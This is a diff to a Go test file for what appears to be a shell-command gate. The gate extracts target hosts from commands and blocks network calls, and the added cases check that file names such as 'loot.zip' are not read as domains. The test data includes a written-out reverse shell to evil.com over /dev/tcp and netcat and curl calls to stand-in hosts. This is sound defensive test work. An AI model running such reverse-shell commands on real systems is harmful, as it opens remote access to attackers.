@@ -61,6 +61,10 @@ func TestCommandTargets(t *testing.T) {
 		{`curl http://evil.c\om/ http://{in,x}.htb/`, []string{"evil.com", "in.htb", "x.htb"}},
 		{"bash -i >& /dev/tcp/evil.com/4444 0>&1", []string{"evil.com"}},
 		{"exec 3<>/dev/udp/'evil.com'/53", []string{"evil.com"}},
+		{"python3 exploit.py; unzip loot.zip; perl x.pl > notes.md", nil},
+		{"nmap evil.sh", []string{"evil.sh"}},
+		{"curl https://evil.py/", []string{"evil.py"}},
+		{"nc evil.zip 443", []string{"evil.zip"}},
 	} {
 		if got := newShellCommand(t.Context(), c.cmd, Workspace{}).targets(); !slices.Equal(got, c.want) {
 			t.Errorf("%q: got %v, want %v", c.cmd, got, c.want)
@@ -5815,6 +5819,8 @@ func TestShellGateUnknownProgramFileNames(t *testing.T) {
 		{"T=nmap; $T evil.com", true},
 		{"T=nmap; $T in.htb", false},
 		{"bash -c 'cat $1' notes.md", false},
+		{"bash -c 'unzip $1' loot.zip", false},
+		{"T=curl; $T evil.zip", true},
 		{"$EDITOR notes.txt", true},
 	} {
 		if got, msg := gateBlocks(t, c.cmd, ws); got != c.blocked {
